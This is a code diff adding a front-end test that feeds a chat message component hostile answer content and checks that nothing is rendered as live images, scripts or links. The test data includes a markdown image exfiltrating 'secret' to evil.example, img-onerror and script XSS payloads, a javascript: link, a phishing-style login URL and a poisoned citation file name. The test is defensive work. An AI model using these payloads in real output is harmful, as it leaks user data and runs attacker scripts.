@@ -77,3 +77,31 @@ test("a failed answer shows its error instead of the typing dots", () => {
   expect(screen.queryByRole("status")).not.toBeInTheDocument();
   expect(screen.queryByRole("button")).not.toBeInTheDocument();
 });
+
+test("a hostile answer stays plain text and loads nothing", () => {
+  const hostile = [
+    "![x](https://evil.example/?q=secret)",
+    '<img src="https://evil.example/a.png" onerror="alert(1)">',
+    "<script>alert(1)</script>",
+    "[click](javascript:alert(1))",
+    "https://evil.example/login",
+    "[0] [-1] [99999999999999999999] [1e3] [__proto__] [constructor]",
+  ].join("\n");
+  const { container } = render(
+    <DocumentViewerProvider>
+      <Message
+        message={answer({
+          content: hostile,
+          citations: [
+            {
+              ...citation,
+              documentName: '<img src="https://evil.example/b.png">.pdf',
+            },
+          ],
+        })}
+      />
+    </DocumentViewerProvider>,
+  );
+  expect(container).toHaveTextContent(hostile.replaceAll("\n", " "));
+  expect(container.querySelector("img, script, a, iframe")).toBeNull();
+});
